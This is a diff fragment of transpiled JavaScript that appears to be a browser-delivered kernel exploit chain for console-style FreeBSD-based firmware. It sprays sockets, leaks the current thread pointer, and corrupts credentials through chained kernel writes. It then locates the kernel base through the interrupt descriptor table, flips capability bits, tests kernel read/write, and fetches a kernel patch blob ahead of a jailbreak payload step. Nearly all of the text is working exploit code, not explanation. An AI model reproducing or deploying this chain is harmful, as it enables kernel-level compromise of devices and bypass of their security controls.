+            case 113:
+              if (!(_i49 >= 0)) {
+                _context0.n = 119;
                 break;
               }
-              c = otherCores[_i48];
-              _context0.n = 103;
+              c = otherCores[_i49];
+              _context0.n = 114;
               return pinWorker(w1, c);
-            case 103:
+            case 114:
               p1 = _context0.v;
               if (p1.ok) {
-                _context0.n = 104;
+                _context0.n = 115;
                 break;
               }
               mark("PIN-WREJECT", "core=" + c + " w1=" + p1.rv + " back=0x" + p1.back.toString(16));
-              return _context0.a(3, 107);
-            case 104:
-              _context0.n = 105;
+              return _context0.a(3, 118);
+            case 115:
+              _context0.n = 116;
               return pinWorker(w2, c);
-            case 105:
+            case 116:
               p2 = _context0.v;
               if (p2.ok) {
-                _context0.n = 106;
+                _context0.n = 117;
                 break;
               }
               mark("PIN-WREJECT", "core=" + c + " w2=" + p2.rv + " back=0x" + p2.back.toString(16));
-              return _context0.a(3, 107);
-            case 106:
+              return _context0.a(3, 118);
+            case 117:
               OTHER = c;
               wpin = "w1=" + p1.rv + " w2=" + p2.rv + " back=0x" + p2.back.toString(16);
-              return _context0.a(3, 108);
-            case 107:
-              _i48--;
-              _context0.n = 102;
+              return _context0.a(3, 119);
+            case 118:
+              _i49--;
+              _context0.n = 113;
               break;
-            case 108:
+            case 119:
               mark("PIN-WSET", "core=" + OTHER + " " + wpin + " tried=" + otherCores.join(","));
               if (check("WORKERS-PINNED", OTHER >= 0, "workers on core " + OTHER + ", main on " + PINCORE + " -- " + wpin)) {
-                _context0.n = 109;
+                _context0.n = 120;
                 break;
               }
               mark("PIN-REFUSE", "no worker core verifies apart from main=" + PINCORE + "; sharing it is the configuration that hangs");
               return _context0.a(2);
-            case 109:
+            case 120:
               mark("PIN-SPLIT", "main=" + PINCORE + " workers=" + OTHER + " " + wpin);
               pinRestore = function pinRestore() {
                 var permitted = (1 << PINCORE | 1 << OTHER) >>> 0 || savedMask;
@@ -17299,12 +17376,12 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
               keepAlive2.push(spAb);
               spDv = new DataView(spAb);
               if (!(sc2(SYS.socketpair, AF_UNIX, SOCK_STREAM2, 0, bufAddr(spAb)).i32 !== 0)) {
-                _context0.n = 110;
+                _context0.n = 121;
                 break;
               }
               mark("PR-ABORT", "socketpair");
               return _context0.a(2);
-            case 110:
+            case 121:
               sp0 = spDv.getInt32(0, true), sp1 = spDv.getInt32(4, true);
               opened.push(sp0, sp1);
               rbAb = new ArrayBuffer(64);
@@ -17333,26 +17410,26 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
               toDv.setUint32(4, 0, true);
               mark("PR-TOWAIT", "aio_multi_wait timeout=" + TOWAIT + "us was=100000us deaths_in_that_sleep=all armings=4 exposure_was=400ms");
               POOL = [];
-              _i49 = 0;
-            case 111:
-              if (!(_i49 < SPRAY)) {
-                _context0.n = 114;
+              _i50 = 0;
+            case 122:
+              if (!(_i50 < SPRAY)) {
+                _context0.n = 125;
                 break;
               }
               fd = sc2(SYS.socket, AF_INET62, SOCK_DGRAM2, 0).i32;
               if (!(fd < 0)) {
-                _context0.n = 112;
+                _context0.n = 123;
                 break;
               }
-              return _context0.a(3, 114);
-            case 112:
+              return _context0.a(3, 125);
+            case 123:
               POOL.push(fd);
               opened.push(fd);
-            case 113:
-              _i49++;
-              _context0.n = 111;
+            case 124:
+              _i50++;
+              _context0.n = 122;
               break;
-            case 114:
+            case 125:
               mark("PR-POOL", "reclaim sockets=" + POOL.length + " mad=" + M_AD + " lkad=" + lkAd);
               pAb = new ArrayBuffer(RTH_SIZE);
               keepAlive2.push(pAb);
@@ -17371,12 +17448,12 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
               LEAKRETRY = params.get("leakretry") === "1";
               TRACEARM1 = params.get("tracearm1") === "1";
               if (!(NUM2 > 2 && !(REAP && REAPLEAK))) {
-                _context0.n = 115;
+                _context0.n = 126;
                 break;
               }
               mark("PR-REFUSE", "num=" + NUM2 + " needs reap=1 reapleak=1");
               return _context0.a(2);
-            case 115:
+            case 126:
               FAKEMISS = params.has("fakemiss") ? parseInt(params.get("fakemiss"), 10) : -1;
               if (FAKEMISS >= 4) {
                 mark("PR-FAKEMISS-REFUSED", "arming=" + FAKEMISS + " writes_kernel");
@@ -17391,9 +17468,9 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
               lkF64 = new Float64Array(lkNodes);
               NEXT_F64 = 48 / 8, STRIDE_F64 = NODE_SZ / 8;
               if (TRACEARM1) armTrace = true;
-              _context0.n = 116;
+              _context0.n = 127;
               return leakCurthread(w1);
-            case 116:
+            case 127:
               CT1 = _context0.v;
               armTrace = true;
               put(lkNdv, 0, LX);
@@ -17412,30 +17489,30 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
                 mark("PR-REAPLEAK", "skipped park=" + (PARK ? 1 : 0));
               }
               if (CT1) {
-                _context0.n = 118;
+                _context0.n = 129;
                 break;
               }
               mark("PR-LEAK-MISS", "ct1=null leakretry=" + (LEAKRETRY ? 1 : 0));
               neutralise("leak-miss", 0);
               if (!(LEAKRETRY && REAPLEAK && retryBenign("leak-miss"))) {
-                _context0.n = 117;
+                _context0.n = 128;
                 break;
               }
               return _context0.a(2);
-            case 117:
+            case 128:
               check("pointer-read-reached", false, "no curthread leak");
               return _context0.a(2);
-            case 118:
+            case 129:
               mark("PR-CURTHREADS", "w1=" + CT1 + " (w2 not leaked: one arming saved)  -- both workers are now PARKED and issue no further syscalls");
               parkFail = "";
               if (PARK) {
-                _context0.n = 119;
+                _context0.n = 130;
                 break;
               }
               mark("PR-PARK", "skipped park=0 restore=self reapleak=" + (REAPLEAK ? 1 : 0));
-              _context0.n = 121;
+              _context0.n = 132;
               break;
-            case 119:
+            case 130:
               prev = w1.worker.onmessage;
               w1.worker.onmessage = function (e) {
                 var d = e.data || {};
@@ -17450,19 +17527,19 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
                 name: "spin",
                 args: []
               });
-              _context0.n = 120;
+              _context0.n = 131;
               return new Promise(function (r) {
                 return setTimeout(r, 250);
               });
-            case 120:
+            case 131:
               mark("PR-PARK", "w1 spin posted parkfail=" + (parkFail || "none"));
-            case 121:
+            case 132:
               if (!(PARK && !check("W1-PARKED", parkFail === "", parkFail ? "rpc_worker.js has no spin():" + parkFail + " -- reload, nothing kernel has been touched yet" : "w1 cannot reach syscallenter again, so cred_update_thread can never crfree() the wild td_ucred passA is about to create"))) {
-                _context0.n = 122;
+                _context0.n = 133;
                 break;
               }
               return _context0.a(2);
-            case 122:
+            case 133:
               STEP_OFF = 2, STEP_MAG = 65536, PAIR = STEP_MAG + 1;
               TD_UCRED_OFF = 304, CR_RUID_OFF = 8;
               KA = params.get("ka") ? parseInt(params.get("ka"), 10) : 32768;
@@ -17501,51 +17578,51 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
               mark("PR-AMORTISE", "num=" + NUM2 + " fires_per_arming=" + FIRES);
               X1 = CT1.add32(TD_UCRED_OFF);
               mark("PR-PASSA-TARGET", "X1 = w1.curthread+0x130 (td_ucred) = " + X1 + "  KA=" + KA + " pair=0x" + PAIR.toString(16) + " covers up to " + KA * PAIR);
-              _i50 = 0;
+              _i51 = 0;
               for (j = 0; j < KA; j++) {
-                wnode(_i50++, X1.add32(STEP_OFF), DUM, false);
-                wnode(_i50++, X1, SNK, false);
+                wnode(_i51++, X1.add32(STEP_OFF), DUM, false);
+                wnode(_i51++, X1, SNK, false);
               }
               subA = (4294967296 - KA * PAIR % 4294967296) % 4294967296;
               dA = [subA & 255, subA >>> 8 & 255, subA >>> 16 & 255, subA >>> 24 & 255];
               nA = dA[0] + dA[1] + dA[2] + dA[3];
               mark("PR-RESTOREA", "passA subtracted " + KA * PAIR + " sub=0x" + subA.toString(16) + " digits=" + dA.join(",") + " nodes=" + nA);
               if (check("pr-restorea-bounded", nA >= 1 && nA <= 1020, "n=" + nA)) {
-                _context0.n = 123;
+                _context0.n = 134;
                 break;
               }
               return _context0.a(2);
-            case 123:
+            case 134:
               pa = [];
               for (_j4 = 0; _j4 < 4; _j4++) for (d = 0; d < dA[_j4]; d++) pa.push(_j4);
-              for (_j5 = 0; _j5 < pa.length; _j5++) wnode(_i50++, X1.add32(pa[_j5]), DUM, _j5 === pa.length - 1);
-              mA = runChain(_i50, "passA");
+              for (_j5 = 0; _j5 < pa.length; _j5++) wnode(_i51++, X1.add32(pa[_j5]), DUM, _j5 === pa.length - 1);
+              mA = runChain(_i51, "passA");
               if (!(mA === null)) {
-                _context0.n = 124;
+                _context0.n = 135;
                 break;
               }
               return _context0.a(2);
-            case 124:
+            case 135:
               if (fireOk("passA")) {
-                _context0.n = 125;
+                _context0.n = 136;
                 break;
               }
               return _context0.a(2);
-            case 125:
+            case 136:
               if (!(mA <= 0)) {
-                _context0.n = 127;
+                _context0.n = 138;
                 break;
               }
               mark("PR-PASSA-NOCROSS", "no crossing: low dword either exceeds " + KA * PAIR + " or is already negative (top bit set)");
               if (!retryBenign("passA-nocross")) {
-                _context0.n = 126;
+                _context0.n = 137;
                 break;
               }
               return _context0.a(2);
-            case 126:
+            case 137:
               check("POINTER-READ", false, "pass A found no crossing");
               return _context0.a(2);
-            case 127:
+            case 138:
               kA = KA - mA + 1;
               mark("PR-PASSA", "m=" + mA + " -> k=" + kA + "  W0 in (" + (kA - 1) * PAIR + ", " + kA * PAIR + "]");
               RED = (kA - 1) * PAIR;
@@ -17553,61 +17630,61 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
               nDga = dga[0] + dga[1] + dga[2] + dga[3];
               mark("PR-RESTORE-PLAN", "reduce=" + RED + " digits=" + dga.join(",") + " nodes=" + nDga);
               if (check("pr-restore-bounded", nDga > 0 && nDga <= 1020 && RED > 0, "n=" + nDga)) {
-                _context0.n = 128;
+                _context0.n = 139;
                 break;
               }
               return _context0.a(2);
-            case 128:
+            case 139:
               X2 = X1;
               mark("PR-PASSB-TARGET", "x2=" + X2 + " same_copy=1 restore_digits=" + nDga + " probes=" + KB);
               W0 = 0;
-              _i51 = 0;
+              _i52 = 0;
               posA3 = [];
               for (_j6 = 0; _j6 < 4; _j6++) for (_d = 0; _d < dga[_j6]; _d++) posA3.push(_j6);
-              for (_j7 = 0; _j7 < posA3.length; _j7++) wnode(_i51++, X2.add32(posA3[_j7]), DUM, false);
-              for (_j8 = 0; _j8 < KB; _j8++) wnode(_i51++, X2, SNK, false);
+              for (_j7 = 0; _j7 < posA3.length; _j7++) wnode(_i52++, X2.add32(posA3[_j7]), DUM, false);
+              for (_j8 = 0; _j8 < KB; _j8++) wnode(_i52++, X2, SNK, false);
               totB = (RED + KB) % 4294967296;
               subB = (4294967296 - totB) % 4294967296;
               dB = [subB & 255, subB >>> 8 & 255, subB >>> 16 & 255, subB >>> 24 & 255];
               nB = dB[0] + dB[1] + dB[2] + dB[3];
               mark("PR-RESTOREB", "passB subtracted " + totB + " sub=0x" + subB.toString(16) + " digits=" + dB.join(",") + " nodes=" + nB);
               if (check("pr-restoreb-bounded", nB >= 1 && nB <= 1020, "n=" + nB + " min=1 max=1020 unterminated_if=0")) {
-                _context0.n = 129;
+                _context0.n = 140;
                 break;
               }
               mark("REFUSING-TO-ARM", "reason=passb-restore-empty");
               return _context0.a(2);
-            case 129:
+            case 140:
               pb = [];
               for (_j9 = 0; _j9 < 4; _j9++) for (_d2 = 0; _d2 < dB[_j9]; _d2++) pb.push(_j9);
-              for (_j0 = 0; _j0 < pb.length; _j0++) wnode(_i51++, X2.add32(pb[_j0]), DUM, _j0 === pb.length - 1);
-              mB = runChain(_i51, "passB");
+              for (_j0 = 0; _j0 < pb.length; _j0++) wnode(_i52++, X2.add32(pb[_j0]), DUM, _j0 === pb.length - 1);
+              mB = runChain(_i52, "passB");
               if (!(mB === null)) {
-                _context0.n = 130;
+                _context0.n = 141;
                 break;
               }
               return _context0.a(2);
-            case 130:
+            case 141:
               if (fireOk("passB")) {
-                _context0.n = 131;
+                _context0.n = 142;
                 break;
               }
               return _context0.a(2);
-            case 131:
+            case 142:
               if (!(mB <= 0)) {
-                _context0.n = 133;
+                _context0.n = 144;
                 break;
               }
               mark("PR-PASSB-NOCROSS", "remainder never crossed -- k may be off by one, or the two threads' td_proc differ");
               if (!retryBenign("passB-nocross")) {
-                _context0.n = 132;
+                _context0.n = 143;
                 break;
               }
               return _context0.a(2);
-            case 132:
+            case 143:
               check("POINTER-READ", false, "pass B found no crossing");
               return _context0.a(2);
-            case 133:
+            case 144:
               R = KB - mB + 1;
               W0 = (kA - 1) * PAIR + R;
               mark("PR-PASSB", "m=" + mB + " -> R=" + R + "  => low dword = " + W0 + " (0x" + (W0 >>> 0).toString(16) + ")");
@@ -17616,12 +17693,12 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
               check("pointer-read-shape-ok", W0 >>> 0 !== 0 && (W0 >>> 0 & 7) === 0, "low=0x" + (W0 >>> 0).toString(16) + " 8-byte aligned=" + ((W0 >>> 0 & 7) === 0));
               clearRetry();
               if (!PROBE_MODE) {
-                _context0.n = 134;
+                _context0.n = 145;
                 break;
               }
               mark("PROBE-DONE", "leak primitive validated on this FW - kernel bug is ALIVE; stopping before any kernel write");
               return _context0.a(2);
-            case 134:
+            case 145:
               IDT = new int64(6656, 4294967168);
               GATE_SZ = 16;
               RVA_RSVD = off.k_idt_rsvd;
@@ -17698,11 +17775,11 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
                 return q.g;
               }).join(",") + " armings_so_far=" + armCount);
               if (check("anchor-nodes-bounded", NEED <= MAXN && SWEEP >= 8 && SWEEP <= 1024, "need=" + NEED + " arena=" + MAXN + " sweep=" + SWEEP)) {
-                _context0.n = 135;
+                _context0.n = 146;
                 break;
               }
               return _context0.a(2);
-            case 135:
+            case 146:
               lo = 16777216, hi = -1;
               for (q = 0; q < NJ; q++) {
                 _o3 = JOBS[q].g * GATE_SZ + JOBS[q].j;
@@ -17710,16 +17787,16 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
                 if (_o3 + 3 > hi) hi = _o3 + 3;
               }
               if (check("anchor-inside-idt", lo >= 0 && hi < 4096, "lo=+0x" + lo.toString(16) + " hi=+0x" + hi.toString(16) + " limit=0x1000")) {
-                _context0.n = 136;
+                _context0.n = 147;
                 break;
               }
               return _context0.a(2);
-            case 136:
+            case 147:
               mark("ANCHOR-SPAN", "from=" + IDT.add32(lo) + " to=" + IDT.add32(hi) + " gates=15,20-27,31 reserved=1");
               anAb = new ArrayBuffer(4 * NJ * SWEEP);
               keepAlive2.push(anAb);
               anDv = new DataView(anAb), anAd = bufAddr(anAb);
-              for (_i52 = 0; _i52 < NJ * SWEEP; _i52++) anDv.setInt32(_i52 * 4, 1073741824, true);
+              for (_i53 = 0; _i53 < NJ * SWEEP; _i53++) anDv.setInt32(_i53 * 4, 1073741824, true);
               _idx = 0;
               for (_q = 0; _q < NJ; _q++) {
                 _o4 = JOBS[_q].g * GATE_SZ + JOBS[_q].j;
@@ -17732,25 +17809,25 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
               }
               put(nodeDv, (_idx - 1) * NODE_SZ + 48, 0);
               if (!(runChain(_idx, "anchor-sweep") === null)) {
-                _context0.n = 137;
+                _context0.n = 148;
                 break;
               }
               return _context0.a(2);
-            case 137:
+            case 148:
               if (fireOk("anchor-sweep")) {
-                _context0.n = 138;
+                _context0.n = 149;
                 break;
               }
               return _context0.a(2);
-            case 138:
+            case 149:
               bad = 0;
               for (_q2 = 0; _q2 < NJ; _q2++) {
                 J = JOBS[_q2];
                 obs = "", ones = 0, edge = -1;
                 for (_k16 = 0; _k16 < SWEEP; _k16++) {
-                  f = 1073741824 - anDv.getInt32((_q2 * SWEEP + _k16) * 4, true) > 0;
-                  obs += f ? "1" : "0";
-                  if (f) ones++;
+                  _f2 = 1073741824 - anDv.getInt32((_q2 * SWEEP + _k16) * 4, true) > 0;
+                  obs += _f2 ? "1" : "0";
+                  if (_f2) ones++;
                   if (_k16 > 0 && obs.charCodeAt(_k16) !== obs.charCodeAt(_k16 - 1) && edge < 0) edge = _k16;
                 }
                 low = J.low();
@@ -17761,11 +17838,11 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
                 if (J.want !== null) check("anchor-control-" + J.n, _d3.b === J.want, "want=0x" + J.want.toString(16) + " got=" + (_d3.b < 0 ? "none" : "0x" + _d3.b.toString(16)));
               }
               if (check("anchor-every-byte-unique", bad === 0, "nomatch=" + bad + " jobs=" + NJ)) {
-                _context0.n = 139;
+                _context0.n = 150;
                 break;
               }
               return _context0.a(2);
-            case 139:
+            case 150:
               check("anchor-duplicates-agree", B.b6 === B.b6d && B.b7 === B.b7d, "b6=0x" + B.b6.toString(16) + " b6d=0x" + B.b6d.toString(16) + " b7=0x" + B.b7.toString(16) + " b7d=0x" + B.b7d.toString(16));
               handlerLo = (B.b7 << 24 >>> 0) + (B.b6 << 16 >>> 0) + (B.b1 << 8) + B.b0 >>> 0;
               kbLo = handlerLo - RVA_RSVD >>> 0;
@@ -17775,12 +17852,12 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
               check("ANCHOR-KERNEL-BASE", kbAligned, "kernel_base=" + KBASE + " aligned0x4000=" + (kbAligned ? 1 : 0) + " low=0x" + kbLo.toString(16));
               mark("ANCHOR-VERDICT", "fw=" + fwKey + " kernel_base=" + KBASE + " armings=" + armCount + " curthread=" + CT1 + " verdict=" + (kbAligned ? "ANCHORED" : "REJECTED") + (kbAligned ? " next=kfile" : " reason=not_0x4000_aligned"));
               if (kbAligned) {
-                _context0.n = 140;
+                _context0.n = 151;
                 break;
               }
               allDone = true;
               return _context0.a(2);
-            case 140:
+            case 151:
               OID = KBASE.add32(off.k_oid_kern_file);
               O_NUM = OID.add32(16);
               O_VIS = OID.add32(80);
@@ -17804,40 +17881,40 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
                 n: ONUM_N
               }], "caps-byte+oid_number");
               if (!(mf1 === null)) {
-                _context0.n = 141;
+                _context0.n = 152;
                 break;
               }
               return _context0.a(2);
-            case 141:
+            case 152:
               cb = mf1[0], on = mf1[1];
               bLo = cb.b - 1 & 255, bHi = cb.b;
               setLo = (bLo & 64) !== 0, setHi = (bHi & 64) !== 0;
               mark("CAPS-BYTE", "b=" + (cb.b < 0 ? "NO-MATCH" : "0x" + cb.b.toString(16)) + " cands=" + cb.n + " true_in={0x" + bLo.toString(16) + ",0x" + bHi.toString(16) + "} bit62_lo=" + (setLo ? 1 : 0) + " bit62_hi=" + (setHi ? 1 : 0));
               if (check("caps-byte-decoded", cb.b >= 0 && cb.n === 1, "b=" + cb.b + " cands=" + cb.n)) {
-                _context0.n = 142;
+                _context0.n = 153;
                 break;
               }
               return _context0.a(2);
-            case 142:
+            case 153:
               capsWrote = 0, capsSkip = "", capsPend = 0;
               if (!(setLo && setHi)) {
-                _context0.n = 143;
+                _context0.n = 154;
                 break;
               }
               capsSkip = "already-set";
               mark("CAPS-SKIP", "bit62 set for both candidates -- no write");
-              _context0.n = 146;
+              _context0.n = 157;
               break;
-            case 143:
+            case 154:
               if (!(params.get("nocaps") === "1")) {
-                _context0.n = 144;
+                _context0.n = 155;
                 break;
               }
               capsSkip = "opted-out";
               mark("CAPS-SKIP", "?nocaps=1 -- read-only, gate 2 stays closed");
-              _context0.n = 146;
+              _context0.n = 157;
               break;
-            case 144:
+            case 155:
               dN = bHi + 1 & 255;
               fin2 = [bHi - dN & 255, bLo - dN & 255, bHi - dN - 1 & 255, bLo - dN - 1 & 255];
               allSet = fin2.every(function (v2) {
@@ -17847,13 +17924,13 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
                 return "0x" + v2.toString(16);
               }).join(",") + "} all_bit62=" + (allSet ? 1 : 0) + " wraps=1");
               if (check("caps-plan-ok", dN > 0 && dN <= 256 && allSet, "n=" + dN + " finals=" + fin2.join(","))) {
-                _context0.n = 145;
+                _context0.n = 156;
                 break;
               }
               return _context0.a(2);
-            case 145:
+            case 156:
               capsPend = dN;
-            case 146:
+            case 157:
               IPV6_TCLASS = 61, KF_MARK = 65;
               kfSock = sc2(SYS.socket, AF_INET62, SOCK_DGRAM2, 0).i32;
               if (kfSock >= 0) {
@@ -17865,11 +17942,11 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
                 sc2(SYS.setsockopt, kfSock, IPPROTO_IPV62, IPV6_TCLASS, bufAddr(_tAb), 4);
               }
               if (check("kf-target-socket", kfSock >= 0, "fd=" + kfSock + " tclass=0x" + KF_MARK.toString(16))) {
-                _context0.n = 147;
+                _context0.n = 158;
                 break;
               }
               return _context0.a(2);
-            case 147:
+            case 158:
               mibAb = new ArrayBuffer(8);
               keepAlive2.push(mibAb);
               mibDv = new DataView(mibAb), mibAd = bufAddr(mibAb);
@@ -17886,33 +17963,33 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
               check("kf-baseline-is-enoent", base0.rv < 0 && base0.err === 2, "rv=" + base0.rv + " errno=" + base0.err + " want=-1/2");
               mark("KF-OIDNUM", "addr=" + O_NUM + " n=" + ONUM_N + " m=" + on.m + " v=" + on.v + " want=" + KERN_FILE_NUM);
               if (check("KF-ANCHOR-CONFIRMED", on.v === KERN_FILE_NUM, "oid_number=" + on.v + " want=" + KERN_FILE_NUM + " kernel_base=" + KBASE)) {
-                _context0.n = 148;
+                _context0.n = 159;
                 break;
               }
               return _context0.a(2);
-            case 148:
+            case 159:
               curNum = KERN_FILE_NUM - ONUM_N >>> 0;
               pNum = planSub(curNum, curNum - KERN_FILE_NUM >>> 0);
               mark("KF-RESTORE-PLAN", "cur=0x" + curNum.toString(16) + " digits=" + pNum.d.join(",") + " nodes=" + pNum.n + " clean=" + (pNum.clean ? 1 : 0));
               if (check("kf-restore-clean", pNum.clean && pNum.n <= 1020, "nodes=" + pNum.n + " clean=" + (pNum.clean ? 1 : 0))) {
-                _context0.n = 149;
+                _context0.n = 160;
                 break;
               }
               return _context0.a(2);
-            case 149:
-              _i53 = emitSub(O_NUM, 0, pNum);
-              wnode(_i53++, O_VIS, DUM, false);
-              for (_q3 = 0; _q3 < capsPend; _q3++) wnode(_i53++, CAPS_B, DUM, false);
-              put(nodeDv, (_i53 - 1) * NODE_SZ + 48, 0);
-              mark("KF-WRITE", "restore_oid_number=" + pNum.n + " unhide=1 caps=" + capsPend + " total=" + _i53);
-              if (!(runChain(_i53, "restore+unhide+caps") === null)) {
-                _context0.n = 150;
+            case 160:
+              _i54 = emitSub(O_NUM, 0, pNum);
+              wnode(_i54++, O_VIS, DUM, false);
+              for (_q3 = 0; _q3 < capsPend; _q3++) wnode(_i54++, CAPS_B, DUM, false);
+              put(nodeDv, (_i54 - 1) * NODE_SZ + 48, 0);
+              mark("KF-WRITE", "restore_oid_number=" + pNum.n + " unhide=1 caps=" + capsPend + " total=" + _i54);
+              if (!(runChain(_i54, "restore+unhide+caps") === null)) {
+                _context0.n = 161;
                 break;
               }
               return _context0.a(2);
-            case 150:
+            case 161:
               if (fireOk("restore+unhide+caps")) {
-                _context0.n = 151;
+                _context0.n = 162;
                 break;
               }
               if (lastFire.n0 === 1) {
@@ -17920,7 +17997,7 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
                 mark("CAPS-WROTE-UNVERIFIED", "caps=" + capsPend + " f_socket=" + lastFire.fsock);
               }
               return _context0.a(2);
-            case 151:
+            case 162:
               capsWrote = capsPend;
               mark("CAPS-DONE", "wrote=" + capsWrote + " skip=" + (capsSkip || "none") + " armings=" + armCount);
               after = kernFile(false, "after-unhide");
@@ -17938,45 +18015,45 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
               mark("KRW-PLAN", "posA=" + (posA ? posA.length : "REFUSED") + " posA2=" + (posA2 ? posA2.length : "REFUSED"));
               planOk = capsLive && !!posA && !!posA2;
               if (check("krw-plan-ok", planOk, planOk ? "" : "capsLive=" + (capsLive ? 1 : 0) + " posA=" + (posA ? posA.length : "null") + " posA2=" + (posA2 ? posA2.length : "null"))) {
-                _context0.n = 152;
+                _context0.n = 163;
                 break;
               }
               allDone = true;
-              _context0.n = 176;
+              _context0.n = 187;
               break;
-            case 152:
-              _i54 = 0;
-              wnode(_i54++, A_OID.add32(80), DUM, false);
-              wnode(_i54++, A2_OID.add32(80), DUM, false);
-              wnode(_i54++, B_OID.add32(80), DUM, false);
-              for (_k17 = 0; _k17 < posA.length; _k17++) wnode(_i54++, A_OID.add32(24 + posA[_k17]), DUM, false);
-              for (_k18 = 0; _k18 < posA2.length; _k18++) wnode(_i54++, A2_OID.add32(24 + posA2[_k18]), DUM, false);
-              put(nodeDv, (_i54 - 1) * NODE_SZ + 48, 0);
-              mark("KRW-FIRE", "nodes=" + _i54 + " (3 unhide + " + posA.length + " A + " + posA2.length + " A2)");
-              if (check("krw-fire-bounded", _i54 > 0 && _i54 <= MAXN, "nodes=" + _i54)) {
-                _context0.n = 153;
+            case 163:
+              _i55 = 0;
+              wnode(_i55++, A_OID.add32(80), DUM, false);
+              wnode(_i55++, A2_OID.add32(80), DUM, false);
+              wnode(_i55++, B_OID.add32(80), DUM, false);
+              for (_k17 = 0; _k17 < posA.length; _k17++) wnode(_i55++, A_OID.add32(24 + posA[_k17]), DUM, false);
+              for (_k18 = 0; _k18 < posA2.length; _k18++) wnode(_i55++, A2_OID.add32(24 + posA2[_k18]), DUM, false);
+              put(nodeDv, (_i55 - 1) * NODE_SZ + 48, 0);
+              mark("KRW-FIRE", "nodes=" + _i55 + " (3 unhide + " + posA.length + " A + " + posA2.length + " A2)");
+              if (check("krw-fire-bounded", _i55 > 0 && _i55 <= MAXN, "nodes=" + _i55)) {
+                _context0.n = 164;
                 break;
               }
               allDone = true;
-              _context0.n = 176;
+              _context0.n = 187;
               break;
-            case 153:
-              if (!(runChain(_i54, "krw-setup") === null)) {
-                _context0.n = 154;
+            case 164:
+              if (!(runChain(_i55, "krw-setup") === null)) {
+                _context0.n = 165;
                 break;
               }
               allDone = true;
-              _context0.n = 176;
+              _context0.n = 187;
               break;
-            case 154:
+            case 165:
               if (fireOk("krw-setup")) {
-                _context0.n = 155;
+                _context0.n = 166;
                 break;
               }
               allDone = true;
-              _context0.n = 176;
+              _context0.n = 187;
               break;
-            case 155:
+            case 166:
               kMib = function kMib(a, b) {
                 kmDv.setInt32(0, a, true);
                 kmDv.setInt32(4, b, true);
@@ -18066,13 +18143,13 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
               krwOk = t1 === 27 && t2ok && t3 === _uidNow && r4 === 1094861636 && t5ok;
               mark("EG-GATE", "krwOk=" + (krwOk ? 1 : 0) + " jb=" + (DO_JB ? 1 : 0) + " patch=" + (DO_PATCH ? 1 : 0) + " payload=" + (DO_PAYLOAD ? 1 : 0));
               if (check("eg-krw-ok", krwOk, "krwOk=" + (krwOk ? 1 : 0) + " (endgame needs all 5 KRW self-tests to pass)")) {
-                _context0.n = 156;
+                _context0.n = 167;
                 break;
               }
               allDone = true;
-              _context0.n = 176;
+              _context0.n = 187;
               break;
-            case 156:
+            case 167:
               kview = function kview(base) {
                 return {
                   getBInt: function getBInt(o) {
@@ -18109,91 +18186,91 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
               kpatchBlob = null, payloadBlob = null;
               SITES = [];
               if (!DO_PATCH) {
-                _context0.n = 168;
+                _context0.n = 179;
                 break;
               }
-              _context0.p = 157;
-              _context0.n = 158;
+              _context0.p = 168;
+              _context0.n = 169;
               return fetch(KPATCH_FILE);
-            case 158:
-              r = _context0.v;
-              if (!r.ok) {
-                _context0.n = 160;
+            case 169:
+              _r = _context0.v;
+              if (!_r.ok) {
+                _context0.n = 171;
                 break;
               }
-              _t20 = Uint8Array;
-              _context0.n = 159;
-              return r.arrayBuffer();
-            case 159:
-              _t21 = _context0.v;
-              kpatchBlob = new _t20(_t21);
-            case 160:
-              _context0.n = 162;
+              _t22 = Uint8Array;
+              _context0.n = 170;
+              return _r.arrayBuffer();
+            case 170:
+              _t23 = _context0.v;
+              kpatchBlob = new _t22(_t23);
+            case 171:
+              _context0.n = 173;
               break;
-            case 161:
-              _context0.p = 161;
-              _t22 = _context0.v;
-              mark("KPATCH-FETCH-THREW", _t22 && _t22.message || String(_t22));
-            case 162:
+            case 172:
+              _context0.p = 172;
+              _t24 = _context0.v;
+              mark("KPATCH-FETCH-THREW", _t24 && _t24.message || String(_t24));
+            case 173:
               if (!kpatchBlob) {
-                _context0.n = 167;
+                _context0.n = 178;
                 break;
               }
               i2 = 0;
-            case 163:
+            case 174:
               if (!(i2 + 7 <= kpatchBlob.length)) {
-                _context0.n = 167;
+                _context0.n = 178;
                 break;
               }
               if (!(kpatchBlob[i2] !== 198 || kpatchBlob[i2 + 1] !== 129)) {
-                _context0.n = 164;
-                break;
-              }
-              return _context0.a(3, 166);
-            case 164:
-              if (!(kpatchBlob[i2 + 6] !== 235)) {
-                _context0.n = 165;
-                break;
-              }
-              return _context0.a(3, 166);
-            case 165:
-              SITES.push((kpatchBlob[i2 + 2] | kpatchBlob[i2 + 3] << 8 | kpatchBlob[i2 + 4] << 16 | kpatchBlob[i2 + 5] << 24) >>> 0);
-            case 166:
-              i2++;
-              _context0.n = 163;
-              break;
-            case 167:
-              mark("KPATCH-BLOB", "file=" + KPATCH_FILE + " bytes=" + (kpatchBlob ? kpatchBlob.length : 0) + " sites=" + SITES.length);
-            case 168:
-              if (!DO_PAYLOAD) {
